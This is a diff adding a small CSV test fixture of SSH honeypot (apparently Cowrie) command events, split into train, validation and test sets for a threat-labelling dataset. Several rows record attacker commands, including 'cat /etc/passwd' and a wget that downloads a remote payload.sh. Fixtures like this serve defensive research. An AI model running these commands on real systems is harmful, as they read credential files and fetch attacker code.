@@ -1,0 +1,7 @@
+event_id,timestamp,session_id,event_sequence,event_type,command_input,threat_category,label_confidence,provenance,annotation_status,membership,source_file,source_line,exact_duplicate_record,exact_record_hash
+fix.json.01:1,2022-07-01T10:00:01Z,sess_fix_01,1,cowrie.command.input,uname -a,UNKNOWN,,PUBLIC_DATASET,UNLABELED,TRAIN,cowrie.json.fixture1,1,False,e6d18ce29a997bf105f1dacb7b562f66e9ca87b9e263dca674b27a14d648da99
+fix.json.01:2,2022-07-01T10:00:02Z,sess_fix_01,2,cowrie.command.input,cat /etc/passwd,UNKNOWN,,PUBLIC_DATASET,UNLABELED,TRAIN,cowrie.json.fixture1,2,False,6c9be8159c0cd673c83312b189a285096a160acf8d0a37c70692ed98d3ce9238
+fix.json.02:1,2022-07-02T11:00:01Z,sess_fix_09,1,cowrie.command.input,enable,UNKNOWN,,PUBLIC_DATASET,UNLABELED,VALIDATION,cowrie.json.fixture2,1,False,33fabf5aedc6a6dd5da821bc4c7a972877e1fed2bb5f739e2407a2e1e8008514
+fix.json.02:2,2022-07-02T11:00:02Z,sess_fix_09,2,cowrie.command.input,wget http://[REDACTED_IP]/payload.sh,UNKNOWN,,PUBLIC_DATASET,UNLABELED,VALIDATION,cowrie.json.fixture2,2,False,bd6992fa47c9c64759de361927b44af6c97f5ddd34c0959ac5a032140efa8ba9
+fix.json.02:3,2022-07-03T12:00:01Z,sess_fix_05,1,cowrie.command.input,wget http://[REDACTED_IP]/payload.sh,UNKNOWN,,PUBLIC_DATASET,UNLABELED,TEST,cowrie.json.fixture2,3,False,89049a45aff1ebbe48a84cc18378ef0bc147e5dfb2062618f4aeca37eebde69b
+fix.json.02:4,2022-07-03T12:00:02Z,sess_fix_05,2,cowrie.command.input,id,UNKNOWN,,PUBLIC_DATASET,UNLABELED,TEST,cowrie.json.fixture2,4,False,f9d9102ae358a045ca286e48b2434ae3cb3bb8f5747fcab0f409861d606fff50
